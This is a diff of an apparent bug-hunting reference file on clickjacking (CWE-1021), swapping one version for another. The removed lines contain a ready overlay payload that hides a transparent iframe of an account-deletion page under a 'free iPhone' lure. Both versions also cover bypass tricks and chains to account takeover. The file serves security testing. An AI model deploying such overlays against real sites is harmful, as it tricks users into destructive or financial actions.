@@ -1,59 +1,36 @@
 ---
 name: "clickjacking"
-source_path: "VULNERABILITIES/WEB/clickjacking.md"
-classification: "CWE folder assignment"
-cwe_id: "CWE-1021"
-cwe_name: "Improper Restriction of Rendered UI Layers or Frames"
-mapping_fit: "Direct"
-classification_note: "The skill explicitly concerns unrestricted framing/UI overlays (clickjacking)."
+cwe_ids: [CWE-1021]
+classification: "single-cwe"
+source_path: "bug-hunting-main/web/references/clickjacking.md"
+placed_in: "CWE-1021"
 ---
-# SKILL: Clickjacking
+# Clickjacking (UI Redressing) Reference
 
-## Version: 1.0 | Domain: web | Trigger: `WEB MODE` + (clickjacking) or pasted request matching this class
+## Attack Surface Signals
+- Sensitive single-click state-changing actions: "Delete Account", "Transfer Funds", "Make Repo Public", "Authorize App", "Allow Camera".
+- Pages missing `X-Frame-Options` and `Content-Security-Policy: frame-ancestors`.
 
----
+## Testing Methodology
+1. **Frameability Verification**:
+   - Create local HTML POC:
+     ```html
+     <!DOCTYPE html>
+     <html>
+     <head><title>Clickjacking POC</title></head>
+     <body>
+       <h2>Clickjacking Test</h2>
+       <iframe src="https://target.com/sensitive-action" width="800" height="600"></iframe>
+     </body>
+     </html>
+     ```
+   - Open POC in browser. If target renders inside iframe, target is frameable.
+2. **Header Evaluation**:
+   - Missing `X-Frame-Options: DENY` or `SAMEORIGIN`.
+   - Missing `Content-Security-Policy: frame-ancestors 'none'` or `'self'`.
+3. **Frame-Busting Script Bypasses**:
+   - Sandboxed iframe disabling frame-busting navigation:
+     `<iframe src="..." sandbox="allow-forms allow-scripts">`
 
-## IDENTITY IN THIS SKILL
-UI redress via iframe + transparent overlay. Bug only when sensitive action exists & no X-Frame-Options/CSP frame-ancestors.
-
----
-
-## DETECTION
-`curl -I` for `X-Frame-Options` and `CSP frame-ancestors`. Absent or weak → frame-able.
-
-## EXPLOITATION
-```html
-<style>
-  iframe { width: 1280px; height: 800px; opacity: 0.0001; position: absolute; top: 0; left: 0; }
-  .lure { position: absolute; top: 350px; left: 600px; cursor: pointer; z-index: 1; }
-</style>
-<div class="lure">CLAIM YOUR FREE iPHONE</div>
-<iframe src="https://target.com/account/delete"></iframe>
-```
-
-## PAYLOADS (real, copy-paste, grouped)
-(see above)
-
-## BYPASS TECHNIQUES
-Use `<object>` instead of `<iframe>` if XFO blocks iframe but not object (rare).
-
-## CHAIN POTENTIAL
-Clickjacking → 2FA disable / email change / payment auth → ATO / financial.
-
-## TOOLS
-BurpClickbandit
-
-## COMMANDS
-Burp → Engagement Tools → Generate Clickjacking PoC
-
-## EDGE CASES / NOT-A-BUG TRAPS
-Only counts if exploitable action exists; clickjacking on `/about` is not a bug.
-
-## TRIAGE ANGLE (per platform)
-Show video PoC of overlay + sensitive action. Often closed Informative if no exploitable action shown.
-
-## SEVERITY & CVSS
-4.0–6.0.
-
-## REFERENCES
-PortSwigger Clickjacking
+## Exploit Chains
+- **Clickjacking → Unintended State Execution**: Overlaying transparent iframe over deceptive UI game/button to trick authenticated user into clicking sensitive button.
